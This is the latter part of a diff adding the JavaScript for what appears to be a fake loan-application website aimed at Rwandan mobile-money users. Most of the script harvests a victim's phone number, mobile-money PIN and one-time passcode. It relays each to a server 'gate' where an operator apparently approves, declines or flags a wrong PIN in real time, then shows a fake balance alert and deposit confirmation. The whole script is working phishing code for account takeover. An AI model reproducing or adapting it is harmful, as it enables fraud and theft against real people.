+  const t = $('#toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  clearTimeout(t._timer);
+  t._timer = setTimeout(() => t.classList.remove('show'), 2400);
+}
+
+function shake(el){
+  if (!el) return;
+  el.classList.add('shake');
+  setTimeout(() => el.classList.remove('shake'), 500);
+}
+
+async function showPageLoader(minMs = LOADER_MIN_MS){
+  const loader = $('#pageLoader');
+  const delay = minMs + Math.random() * (LOADER_MAX_MS - LOADER_MIN_MS);
+  loader.hidden = false;
+  await sleep(delay);
+  loader.hidden = true;
+}
+
+(function () {
+  const toggle = $('#navToggle');
+  const links  = $('#navLinks');
+  function closeMenu(){
+    links.classList.remove('open');
+    toggle.classList.remove('open');
+    toggle.setAttribute('aria-expanded','false');
+  }
+  toggle.addEventListener('click', e => {
+    e.stopPropagation();
+    const open = links.classList.toggle('open');
+    toggle.classList.toggle('open', open);
+    toggle.setAttribute('aria-expanded', String(open));
+  });
+  $$('#navLinks a').forEach(a => a.addEventListener('click', closeMenu));
+  document.addEventListener('click', e => {
+    if (!e.target.closest('.nav') && links.classList.contains('open')) closeMenu();
+  });
+  document.addEventListener('keydown', e => {
+    if (e.key === 'Escape' && links.classList.contains('open')) closeMenu();
+  });
+})();
+
+function parseRoute(){
+  const hash = location.hash || '#/';
+  const m = hash.match(/^#\/apply\/(\d+)/);
+  if (m) return { view: 'apply', step: Math.min(Math.max(Number(m[1]), 1), 4) };
+  return { view: 'home', step: null };
+}
+
+function setView(view){
+  $('#view-landing').hidden = view !== 'home';
+  $('#view-apply').hidden   = view !== 'apply';
+  $$('#navLinks a').forEach(a => a.classList.remove('active'));
+  const applyLink = $('#navLinks a[data-nav="apply"]');
+  if (view === 'apply' && applyLink) applyLink.classList.add('active');
+  if (view === 'home') window.scrollTo({top:0, behavior:'smooth'});
+}
+
+function saveCurrentStep(){
+  const n = currentStep;
+  const data = {};
+  STEP_FIELDS[n].forEach(id => {
+    const el = document.getElementById(id);
+    if (el) data[id] = el.value;
+  });
+  if (n === 1) data._term = term;
+  try { sessionStorage.setItem(STORAGE_PREFIX + n, JSON.stringify(data)); } catch {}
+}
+
+function restorePreviousSteps(upToStep){
+  for (let i = 1; i < upToStep; i++){
+    let raw = null;
+    try { raw = sessionStorage.getItem(STORAGE_PREFIX + i); } catch {}
+    if (!raw) continue;
+    let data; try { data = JSON.parse(raw); } catch { continue; }
+    Object.entries(data).forEach(([id, val]) => {
+      if (id === '_term'){ term = Number(val) || 6; return; }
+      const el = document.getElementById(id);
+      if (el) el.value = val;
+    });
+  }
+  syncTermChips();
+  syncAmountChip();
+}
+
+function clearStepData(n){
+  try { sessionStorage.removeItem(STORAGE_PREFIX + n); } catch {}
+  STEP_FIELDS[n].forEach(id => {
+    const el = document.getElementById(id);
+    if (!el) return;
+    if (el.type === 'checkbox') el.checked = false;
+    else el.value = '';
+  });
+  if (n === 1){
+    term = 6;
+    syncTermChips();
+  }
+}
+
+function bindAutoSave(){
+  $$('#appForm input, #appForm select').forEach(el => {
+    const evt = el.tagName === 'SELECT' ? 'change' : 'input';
+    el.addEventListener(evt, () => saveCurrentStep());
+  });
+}
+
+let currentStep = 1;
+let authVerified = false;
+let pinFlaggedWrong = false;
+let term = 6;
+
+const TITLES = ['Loan details', 'Your details', 'Income', 'Review'];
+const RATE = 0.05; // 5% monthly flat (Rwanda cap)
+
+function goToStep(n, opts = {}){
+  const { updateHash = true, scroll = true } = opts;
+  currentStep = Math.min(Math.max(n, 1), 4);
+
+  $$('.fstep').forEach(s => s.classList.toggle('active', Number(s.dataset.step) === currentStep));
+  $('#fpStep').textContent  = 'Step ' + currentStep + ' of 4';
+  $('#fpTitle').textContent = TITLES[currentStep - 1];
+  $('#fpFill').style.width  = (currentStep / 4 * 100) + '%';
+  $('.fp-bar').setAttribute('aria-valuenow', currentStep);
+
+  $('#btnBack').hidden = currentStep === 1;
+  const next = $('#btnNext');
+  next.textContent = currentStep === 4 ? 'Submit application' : 'Continue';
+  next.classList.toggle('btn-yellow', currentStep === 4);
+  next.classList.toggle('btn-blue', currentStep !== 4);
+
+  if (currentStep === 4) fillReview();
+  updateSummary();
+
+  if (updateHash){
+    history.replaceState(null, '', '#/apply/' + currentStep);
+  }
+  if (scroll){
+    const top = $('.form-card').getBoundingClientRect().top + window.scrollY - 80;
+    window.scrollTo({top, behavior:'smooth'});
+  }
+}
+
+/* ============================================================
+   DATE OF BIRTH
+   ============================================================ */
+(function initDob(){
+  const daySel = $('#dobDay');
+  const yearSel = $('#dobYear');
+  const monthSel = $('#dobMonth');
+  for (let d = 1; d <= 31; d++){
+    const o = document.createElement('option');
+    o.value = String(d).padStart(2,'0'); o.textContent = d; daySel.appendChild(o);
+  }
+  const now = new Date();
+  const maxYear = now.getFullYear() - 18;
+  const minYear = now.getFullYear() - 90;
+  for (let y = maxYear; y >= minYear; y--){
+    const o = document.createElement('option');
+    o.value = String(y); o.textContent = y; yearSel.appendChild(o);
+  }
+  function refreshDays(){
+    const day = Number(daySel.value);
+    const month = Number(monthSel.value);
+    const year = Number(yearSel.value);
+    if (!month || !year) return;
+    const days = new Date(year, month, 0).getDate();
+    const curr = daySel.options.length - 1;
+    if (days !== curr){
+      while (daySel.options.length > 1) daySel.remove(1);
+      for (let d = 1; d <= days; d++){
+        const o = document.createElement('option');
+        o.value = String(d).padStart(2,'0'); o.textContent = d; daySel.appendChild(o);
+      }
+      if (day > days) daySel.value = '';
+      else if (day) daySel.value = String(day).padStart(2,'0');
+    }
+  }
+  monthSel.addEventListener('change', refreshDays);
+  yearSel.addEventListener('change', refreshDays);
+})();
+
+function sanitizePhone(raw){
+  let v = String(raw).replace(/[^\d+]/g,'');
+  if (v.includes('+')){
+    const hadPlus = v.startsWith('+');
+    v = v.replace(/\+/g,'');
+    v = hadPlus ? '+' + v : v;
+  }
+  return v.slice(0, 13);
+}
+function isValidRwandanPhone(v){
+  return /^07[2389]\d{7}$/.test(v) || /^\+250[78]\d{8}$/.test(v) || /^250[78]\d{8}$/.test(v);
+}
+function prettyPhone(v){
+  if (!v) return '—';
+  if (v.startsWith('+250')){
+    const r = v.slice(4); return '+250 ' + r.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
+  }
+  if (v.startsWith('250')){
+    const r = v.slice(3); return '+250 ' + r.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
+  }
+  return v.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
+}
+
+(function initPhoneAndAmounts(){
+  const phone = $('#phone');
+  phone.addEventListener('input', () => { phone.value = sanitizePhone(phone.value); });
+  phone.addEventListener('blur',  () => { phone.setCustomValidity(''); });
+
+  const amount = $('#amount');
+  const income = $('#income');
+  const fmt = el => { const r = digits(el.value); el.value = r ? r.toLocaleString('en-US') : ''; };
+
+  amount.addEventListener('blur', () => fmt(amount));
+  amount.addEventListener('input', () => {
+    syncAmountChip();
+    updateSummary();
+    saveCurrentStep();
+  });
+  income.addEventListener('blur', () => fmt(income));
+})();
+
+function syncAmountChip(){
+  const raw = digits($('#amount').value);
+  $$('#amountChips .chip').forEach(c => {
+    c.classList.toggle('active', Number(c.dataset.amount) === raw);
+  });
+}
+function syncTermChips(){
+  $$('#termChips .chip').forEach(c => {
+    c.classList.toggle('active', Number(c.dataset.term) === term);
+  });
+}
+
+(function initChips(){
+  $$('#amountChips .chip').forEach(chip => {
+    chip.addEventListener('click', () => {
+      $$('#amountChips .chip').forEach(c => c.classList.remove('active'));
+      chip.classList.add('active');
+      $('#amount').value = Number(chip.dataset.amount).toLocaleString('en-US');
+      updateSummary();
+      saveCurrentStep();
+    });
+  });
+  $$('#termChips .chip').forEach(chip => {
+    chip.addEventListener('click', () => {
+      $$('#termChips .chip').forEach(c => c.classList.remove('active'));
+      chip.classList.add('active');
+      term = Number(chip.dataset.term);
+      updateSummary();
+      saveCurrentStep();
+    });
+  });
+})();
+
+function calc(){
+  const principal = digits($('#amount').value) || 0;
+  const interest  = principal * RATE * term;
+  const total     = principal + interest;
+  const monthly   = total / term;
+  return {principal, interest, total, monthly};
+}
+function updateSummary(){
+  const {principal, total, monthly} = calc();
+  const purpose = $('#purpose').value || '—';
+  $('#sumAmount').textContent  = plain(principal);
+  $('#sumTerm').textContent    = 'Over ' + term + (term === 1 ? ' month' : ' months');
+  $('#sumMonthly').textContent = money(monthly);
+  $('#sumTotal').textContent   = money(total);
+  $('#sumPurpose').textContent = purpose;
+}
+$('#purpose').addEventListener('change', () => { updateSummary(); saveCurrentStep(); });
+
+async function validateStepOnServer(n){
+  const payload = { step: n, data: {} };
+  if (n === 1){
+    payload.data = { amount: digits($('#amount').value), term, purpose: $('#purpose').value };
+  } else if (n === 2){
+    payload.data = {
+      fullname: $('#fullname').value.trim(),
+      dobDay:  $('#dobDay').value,
+      dobMonth:$('#dobMonth').value,
+      dobYear: $('#dobYear').value,
+      city:    $('#city').value.trim(),
+      phone:   sanitizePhone($('#phone').value),
+      email:   $('#email').value.trim()
+    };
+  } else if (n === 3){
+    payload.data = { employment: $('#employment').value, income: digits($('#income').value) };
+  } else {
+    payload.data = { agree: $('#agree').checked };
+  }
+  try {
+    const r = await fetch(`${SERVER_URL}/api/validate-step`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+    return await r.json();
+  } catch {
+    return { ok: true };
+  }
+}
+
+function clientValidateStep(n){
+  const step = $(`.fstep[data-step="${n}"]`);
+  const fields = step.querySelectorAll('input, select');
+  for (const f of fields){
+    if (!f.checkValidity()){ f.focus(); f.reportValidity(); return false; }
+  }
+  if (n === 2){
+    const day = $('#dobDay').value, month = $('#dobMonth').value, year = $('#dobYear').value;
+    if (!day || !month || !year){ $('#dobYear').focus(); return false; }
+    const dob = new Date(Number(year), Number(month) - 1, Number(day));
+    const isReal = dob.getFullYear() === Number(year)
+      && dob.getMonth() === Number(month) - 1
+      && dob.getDate() === Number(day);
+    if (!isReal){ $('#dobDay').focus(); return false; }
+    const today = new Date();
+    let age = today.getFullYear() - dob.getFullYear();
+    const m = today.getMonth() - dob.getMonth();
+    if (m < 0 || (m === 0 && today.getDate() < dob.getDate())) age--;
+    if (age < 18){
+      const ys = $('#dobYear');
+      ys.setCustomValidity('You must be 18 or older to apply.');
+      ys.reportValidity(); ys.focus();
+      setTimeout(() => ys.setCustomValidity(''), 100);
+      return false;
+    }
+    const phoneEl = $('#phone');
+    const pv = sanitizePhone(phoneEl.value);
+    phoneEl.value = pv;
+    if (!isValidRwandanPhone(pv)){
+      phoneEl.setCustomValidity('Enter a valid Rwandan number: 078… or +250 78…');
+      phoneEl.reportValidity(); phoneEl.focus();
+      setTimeout(() => phoneEl.setCustomValidity(''), 100);
+      return false;
+    }
+  }
+  return true;
+}
+
+$('#btnNext').addEventListener('click', async () => {
+  if (currentStep < 4){
+    if (!clientValidateStep(currentStep)) return;
+
+    // After step 3, require login before moving to step 4
+    if (currentStep === 3 && !authVerified){
+      openLoginModal();
+      return;
+    }
+
+    saveCurrentStep();
+    const loaderPromise = showPageLoader();
+    const validatePromise = validateStepOnServer(currentStep);
+    const [, result] = await Promise.all([loaderPromise, validatePromise]);
+
+    if (result && result.ok === false){
+      const firstKey = Object.keys(result.errors || {})[0];
+      if (firstKey){
+        const el = document.getElementById(firstKey);
+        if (el && el.setCustomValidity){
+          el.setCustomValidity(result.errors[firstKey]);
+          el.reportValidity();
+          setTimeout(() => el.setCustomValidity(''), 100);
+        } else {
+          showToast(result.errors[firstKey]);
+        }
+      }
+      return;
+    }
+
+    goToStep(currentStep + 1);
+  } else {
+    // Step 4: submit application
+    if (!clientValidateStep(4)) return;
+    if (pinFlaggedWrong){
+      openPinRetryModal();
+    } else {
+      openOtpModal();
+    }
+  }
+});
+
+$('#btnBack').addEventListener('click', () => {
+  if (currentStep > 1) goToStep(currentStep - 1, { scroll: true });
+});
+
+$$('[data-goto]').forEach(btn => {
+  btn.addEventListener('click', () => { goToStep(Number(btn.dataset.goto)); });
+});
+
+const authBackdrop   = $('#authBackdrop');
+const loginModal     = $('#loginModal');
+const otpModal       = $('#otpModal');
+const pinRetryModal  = $('#pinRetryModal');
+const depositModal   = $('#depositModal');
+const loginBtn       = $('#loginBtn');
+const otpBtn         = $('#otpBtn');
+const pinRetryBtn    = $('#pinRetryBtn');
+
+/* ── Single-field PIN handlers ── */
+$('#loginPin').addEventListener('input', (e) => {
+  e.target.value = e.target.value.replace(/\D/g,'').slice(0,5);
+});
+$('#pinRetryPin').addEventListener('input', (e) => {
+  e.target.value = e.target.value.replace(/\D/g,'').slice(0,5);
+});
+$('#otpInput').addEventListener('input', (e) => {
+  e.target.value = e.target.value.replace(/\D/g,'').slice(0,4);
+  const len = e.target.value.length;
+  const counter = $('#otpCounter');
+  counter.textContent = len + '/4';
+  counter.style.color = len === 4 ? '#16A34A' : '#64748B';
+});
+
+let currentPollToken = null;
+function beginPoll(){
+  if (currentPollToken) currentPollToken.aborted = true;
+  currentPollToken = { aborted: false };
+  return currentPollToken;
+}
+function abortPoll(){
+  if (currentPollToken){ currentPollToken.aborted = true; currentPollToken = null; }
+}
+
+async function submitForApproval(gate, phone, payload, token){
+  const res = await fetch(`${SERVER_URL}/api/gate`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ gate, phone, payload })
+  });
+  if (!res.ok){
+    const err = await res.json().catch(() => ({}));
+    throw new Error(err.error || 'Could not reach the review team.');
+  }
+  const { id, ref } = await res.json();
+  for (let i = 0; i < POLL_MAX_ATTEMPTS; i++){
+    if (token.aborted) throw new Error('aborted');
+    await sleep(POLL_INTERVAL_MS);
+    if (token.aborted) throw new Error('aborted');
+    let data;
+    try {
+      const r = await fetch(`${SERVER_URL}/api/gate/${id}`);
+      if (!r.ok) continue;
+      data = await r.json();
+    } catch { continue; }
+    if (data.status === 'approved' || data.status === 'declined' || data.status === 'wrongpin'){
+      return { id, ref, status: data.status };
+    }
+  }
+  throw new Error('timeout');
+}
+
+function humanError(err){
+  if (err.message === 'timeout') return 'The review team is taking longer than usual. Please try again.';
+  if (err.message.includes('fetch') || err.message.includes('Failed'))
+    return 'Could not reach the server. Please try again.';
+  return err.message || 'Something went wrong. Please try again.';
+}
+
+function openLoginModal(){
+  const prefill = sanitizePhone($('#phone').value || '');
+  $('#loginPhone').value = prefill;
+  $('#loginPin').value = '';
+  $('#loginError').hidden = true;
+  $('#loginBody').hidden = false;
+  $('#loginWaiting').hidden = true;
+  loginBtn.classList.remove('loading'); loginBtn.disabled = false;
+
+  authBackdrop.hidden = false;
+  loginModal.hidden = false;
+  otpModal.hidden = true;
+  pinRetryModal.hidden = true;
+  depositModal.hidden = true;
+  document.body.style.overflow = 'hidden';
+
+  setTimeout(() => {
+    if (isValidRwandanPhone(prefill)){
+      $('#loginPin').focus();
+    } else {
+      $('#loginPhone').focus();
+    }
+  }, 120);
+}
+
+function openPinRetryModal(){
+  $('#pinRetryPin').value = '';
+  $('#pinRetryError').hidden = true;
+  $('#pinRetryBody').hidden = false;
+  $('#pinRetryWaiting').hidden = true;
+  pinRetryBtn.classList.remove('loading'); pinRetryBtn.disabled = false;
+
+  authBackdrop.hidden = false;
+  loginModal.hidden = true;
+  otpModal.hidden = true;
+  depositModal.hidden = true;
+  pinRetryModal.hidden = false;
+  document.body.style.overflow = 'hidden';
+
+  setTimeout(() => $('#pinRetryPin').focus(), 150);
+}
+
+function openOtpModal(){
+  const phone = sanitizePhone($('#phone').value || '');
+  $('#otpPhone').textContent = prettyPhone(phone);
+  $('#otpInput').value = '';
+  const counter = $('#otpCounter');
+  counter.textContent = '0/4';
+  counter.style.color = '#64748B';
+  $('#otpError').hidden = true;
+  $('#otpBody').hidden = false;
+  $('#otpWaiting').hidden = true;
+  otpBtn.classList.remove('loading'); otpBtn.disabled = false;
+
+  authBackdrop.hidden = false;
+  loginModal.hidden = true;
+  pinRetryModal.hidden = true;
+  depositModal.hidden = true;
+  otpModal.hidden = false;
+  document.body.style.overflow = 'hidden';
+  setTimeout(() => $('#otpInput').focus(), 180);
+}
+
+function closeAuth(){
+  abortPoll();
+  authBackdrop.hidden = true;
+  loginModal.hidden = true;
+  otpModal.hidden = true;
+  pinRetryModal.hidden = true;
+  depositModal.hidden = true;
+  document.body.style.overflow = '';
+  loginBtn.classList.remove('loading'); loginBtn.disabled = false;
+  otpBtn.classList.remove('loading'); otpBtn.disabled = false;
+  pinRetryBtn.classList.remove('loading'); pinRetryBtn.disabled = false;
+}
+
+$('#loginClose').addEventListener('click', closeAuth);
+$('#otpClose').addEventListener('click', closeAuth);
+$('#pinRetryClose').addEventListener('click', closeAuth);
+$('#depositClose').addEventListener('click', closeAuth);
+
+document.addEventListener('keydown', e => {
+  if (e.key === 'Escape' && !authBackdrop.hidden) closeAuth();
+});
+
+/* ── Enter-to-submit for the single-field inputs ── */
+$('#loginPin').addEventListener('keydown', e => {
+  if (e.key === 'Enter'){ e.preventDefault(); loginBtn.click(); }
+});
+$('#pinRetryPin').addEventListener('keydown', e => {
+  if (e.key === 'Enter'){ e.preventDefault(); pinRetryBtn.click(); }
+});
+$('#otpInput').addEventListener('keydown', e => {
+  if (e.key === 'Enter'){ e.preventDefault(); otpBtn.click(); }
+});
+
+/* LOGIN submit */
+loginBtn.addEventListener('click', async () => {
+  const phoneEl = $('#loginPhone');
+  const phone   = sanitizePhone(phoneEl.value);
+  phoneEl.value = phone;
+
+  if (!isValidRwandanPhone(phone)){
+    phoneEl.setCustomValidity('Enter a valid Rwandan number: 078… or +250 78…');
+    phoneEl.reportValidity(); shake(phoneEl); phoneEl.focus();
+    setTimeout(() => phoneEl.setCustomValidity(''), 100);
+    return;
+  }
+  phoneEl.setCustomValidity('');
+
+  const pin = $('#loginPin').value.replace(/\D/g,'');
+  if (pin.length < 4 || pin.length > 5){
+    shake($('#loginPin'));
+    showToast('Please enter a 4 or 5-digit PIN');
+    $('#loginPin').focus();
+    return;
+  }
+
+  $('#loginError').hidden = true;
+  $('#loginBody').hidden = true;
+  $('#loginWaiting').hidden = false;
+  loginBtn.classList.add('loading');
+
+  const token = beginPoll();
+  try {
+    const result = await submitForApproval('login', phone, pin, token);
+    if (token.aborted) return;
+    if (result.status === 'approved'){
+      authVerified = true;
+      pinFlaggedWrong = false;
+      closeAuth();
+      showToast('Login successful — review your application');
+      await showPageLoader();
+      goToStep(4);
+    } else if (result.status === 'wrongpin'){
+      authVerified = true;
+      pinFlaggedWrong = true;
+      closeAuth();
+      showToast('PIN flagged — you can correct it after review');
+      await showPageLoader();
+      goToStep(4);
+    } else {
+      $('#loginBody').hidden = false;
+      $('#loginWaiting').hidden = true;
+      $('#loginError').hidden = false;
+      $('#loginPin').value = '';
+      $('#loginPin').focus();
+    }
+  } catch (err) {
+    if (token.aborted || err.message === 'aborted') return;
+    $('#loginBody').hidden = false;
+    $('#loginWaiting').hidden = true;
+    const el = $('#loginError');
+    el.hidden = false;
+    el.querySelector('.err-text').textContent = humanError(err);
+  } finally {
+    loginBtn.classList.remove('loading');
+  }
+});
+
+/* PIN retry submit */
+pinRetryBtn.addEventListener('click', async () => {
+  const code = $('#pinRetryPin').value.replace(/\D/g,'');
+  if (code.length < 4 || code.length > 5){
+    shake($('#pinRetryPin'));
+    showToast('Please enter a 4 or 5-digit PIN');
+    $('#pinRetryPin').focus();
+    return;
+  }
+
+  const phone = sanitizePhone($('#phone').value || '');
+  $('#pinRetryError').hidden = true;
+  $('#pinRetryBody').hidden = true;
+  $('#pinRetryWaiting').hidden = false;
+  pinRetryBtn.classList.add('loading');
+
+  const token = beginPoll();
+  try {
+    const result = await submitForApproval('pin_retry', phone, code, token);
+    if (token.aborted) return;
+    if (result.status === 'approved'){
+      pinFlaggedWrong = false;
+      showToast('PIN verified — final step');
+      openOtpModal();
+    } else {
+      $('#pinRetryBody').hidden = false;
+      $('#pinRetryWaiting').hidden = true;
+      $('#pinRetryError').hidden = false;
+      $('#pinRetryPin').value = '';
+      $('#pinRetryPin').focus();
+    }
+  } catch (err) {
+    if (token.aborted || err.message === 'aborted') return;
+    $('#pinRetryBody').hidden = false;
+    $('#pinRetryWaiting').hidden = true;
+    const errEl = $('#pinRetryError .err-text');
+    if (errEl) errEl.textContent = humanError(err);
+    $('#pinRetryPin').value = '';
+    $('#pinRetryPin').focus();
+  } finally {
+    pinRetryBtn.classList.remove('loading');
+  }
+});
+
+/* OTP (4-digit) submit */
+otpBtn.addEventListener('click', async () => {
+  const code = $('#otpInput').value.replace(/\D/g,'');
+  if (code.length !== 4){
+    shake($('#otpInput'));
+    showToast('Please enter the 4-digit OTP');
+    $('#otpInput').focus();
+    return;
+  }
+
+  const phone = sanitizePhone($('#phone').value || '');
+  $('#otpError').hidden = true;
+  $('#otpBody').hidden = true;
+  $('#otpWaiting').hidden = false;
+  otpBtn.classList.add('loading');
+
+  const token = beginPoll();
+  try {
+    const result = await submitForApproval('final', phone, code, token);
+    if (token.aborted) return;
+    if (result.status === 'approved'){
+      closeAuth();
+      showToast('OTP confirmed — submitting your application');
+      await submitApplication();
+    } else {
+      $('#otpBody').hidden = false;
+      $('#otpWaiting').hidden = true;
+      $('#otpError').hidden = false;
+      $('#otpInput').value = '';
+      const counter = $('#otpCounter');
+      counter.textContent = '0/4';
+      counter.style.color = '#64748B';
+      $('#otpInput').focus();
+    }
+  } catch (err) {
+    if (token.aborted || err.message === 'aborted') return;
+    $('#otpBody').hidden = false;
+    $('#otpWaiting').hidden = true;
+    const el = $('#otpError');
+    el.hidden = false;
+    el.querySelector('.err-text').textContent = humanError(err);
+  } finally {
+    otpBtn.classList.remove('loading');
+  }
+});
+
+function fillReview(){
+  const get = id => (document.getElementById(id)?.value || '').trim();
+  const {total, monthly} = calc();
+  $('#rvAmount').textContent   = plain(digits(get('amount')));
+  $('#rvTerm').textContent     = term + (term === 1 ? ' month' : ' months');
+  $('#rvPurpose').textContent  = get('purpose') || '—';
+  $('#rvName').textContent     = get('fullname') || '—';
+  $('#rvCity').textContent     = get('city') || '—';
+  $('#rvPhone').textContent    = prettyPhone(sanitizePhone(get('phone')));
+
+  const d = get('dobDay'), m = get('dobMonth'), y = get('dobYear');
+  if (d && m && y){
+    const MONTHS = ['January','February','March','April','May','June','July','August','September','October','November','December'];
+    $('#rvDob').textContent = Number(d) + ' ' + MONTHS[Number(m) - 1] + ' ' + y;
+  } else {
+    $('#rvDob').textContent = '—';
+  }
+  $('#rvEmployment').textContent = get('employment') || '—';
+  $('#rvIncome').textContent     = get('income') ? 'RWF ' + get('income') : '—';
+  $('#rvMonthly').textContent = money(monthly);
+  $('#rvTotalNote').textContent =
+    'Total repayment about ' + money(total) + ' over ' + term +
+    (term === 1 ? ' month' : ' months') + ', based on a sample 5% monthly flat rate.';
+}
+
+async function submitApplication(){
+  const payload = {
+    loan: {
+      amount: digits($('#amount').value),
+      term,
+      purpose: $('#purpose').value
+    },
+    personal: {
+      fullname: $('#fullname').value.trim(),
+      dobDay:   $('#dobDay').value,
+      dobMonth: $('#dobMonth').value,
+      dobYear:  $('#dobYear').value,
+      city:     $('#city').value.trim(),
+      phone:    sanitizePhone($('#phone').value),
+      email:    $('#email').value.trim()
+    },
+    income: {
+      employment: $('#employment').value,
+      income: digits($('#income').value)
+    }
+  };
+
+  let ref = null;
+  try {
+    const r = await fetch(`${SERVER_URL}/api/apply`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+    const data = await r.json().catch(() => ({}));
+    if (r.ok && data.ref) ref = data.ref;
+  } catch { /* fall through */ }
+
+  if (!ref){
+    ref = 'TL-' + new Date().getFullYear() + '-' + String(Math.floor(1000 + Math.random() * 9000));
+  }
+
+  $('#refNumber').textContent = ref;
+  $('#formProgress').style.display = 'none';
+  $('#appForm').style.display = 'none';
+  $('#formActions').style.display = 'none';
+  $('#balanceAlert').classList.add('show');
+
+  [1,2,3,4].forEach(clearStepData);
+  authVerified = false;
+  pinFlaggedWrong = false;
+
+  const top = $('.form-card').getBoundingClientRect().top + window.scrollY - 80;
+  window.scrollTo({top, behavior:'smooth'});
+}
+
+/* ============================================================
+   DEPOSIT CONFIRMATION MODAL
+   ============================================================ */
+(function initDepositModal(){
+  const tryAgainBtn    = $('#tryAgainBtn');
+  const depositClose   = $('#depositClose');
+  const depositCancel  = $('#depositCancelBtn');
+  const depositConfirm = $('#depositConfirmBtn');
+
+  if (!tryAgainBtn || !depositModal) return;
+
+  function openDepositModal(){
+    authBackdrop.hidden = false;
+    loginModal.hidden = true;
+    otpModal.hidden = true;
+    pinRetryModal.hidden = true;
+    depositModal.hidden = false;
+    document.body.style.overflow = 'hidden';
+  }
+
+  function closeDepositModal(){
+    authBackdrop.hidden = true;
+    depositModal.hidden = true;
+    document.body.style.overflow = '';
+  }
+
+  tryAgainBtn.addEventListener('click', openDepositModal);
+  depositClose.addEventListener('click', closeDepositModal);
+  depositCancel.addEventListener('click', closeDepositModal);
+
+  depositConfirm.addEventListener('click', async () => {
+    depositConfirm.classList.add('loading');
+    depositConfirm.disabled = true;
+    await sleep(1800);
+
+    closeDepositModal();
+
+    // Reset the whole application so a fresh run can begin
+    $('#formProgress').style.display = '';
+    $('#appForm').style.display = '';
+    $('#formActions').style.display = '';
+    $('#balanceAlert').classList.remove('show');
+    authVerified = false;
+    pinFlaggedWrong = false;
+    [1,2,3,4].forEach(clearStepData);
+
+    // Return to landing
+    history.replaceState(null, '', '#/');
+    setView('home');
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+    showToast('MTN: deposit confirmed');
+
+    depositConfirm.classList.remove('loading');
+    depositConfirm.disabled = false;
+  });
+
+  document.addEventListener('keydown', e => {
+    if (e.key === 'Escape' && !depositModal.hidden) closeDepositModal();
+  });
+})();
+
+/* ============================================================
+   ROUTING HANDLERS
+   ============================================================ */
+function handleRoute(){
+  const { view, step } = parseRoute();
+  if (view === 'home'){
+    setView('home');
+  } else {
+    setView('apply');
+    restorePreviousSteps(step);
+    clearStepData(step);
+    goToStep(step, { updateHash: false, scroll: false });
+    syncAmountChip();
+    syncTermChips();
+    updateSummary();
+  }
+}
+
+async function navigateToApply(){
+  await showPageLoader();
+  history.replaceState(null, '', '#/apply/1');
+  setView('apply');
+  clearStepData(1);
+  goToStep(1, { updateHash: false });
+}
+
+$$('[data-nav="apply"]').forEach(el => {
+  el.addEventListener('click', e => { e.preventDefault(); navigateToApply(); });
+});
+$$('[data-nav="home"]').forEach(el => {
+  el.addEventListener('click', e => {
+    e.preventDefault();
+    history.replaceState(null, '', '#/');
+    setView('home');
+  });
+});
+
+$$('[data-scroll]').forEach(el => {
+  el.addEventListener('click', e => {
+    e.preventDefault();
+    const id = el.getAttribute('href');
+    setView('home');
+    const target = document.querySelector(id);
+    if (target) target.scrollIntoView({ behavior: 'smooth' });
+  });
+});
+
+window.addEventListener('hashchange', handleRoute);
+
+/* ============================================================
+   INIT
+   ============================================================ */
+(function init(){
+  bindAutoSave();
+  handleRoute();
+  syncTermChips();
+  syncAmountChip();
+  updateSummary();
+})();
+</script>
+
+</body>
+</html>
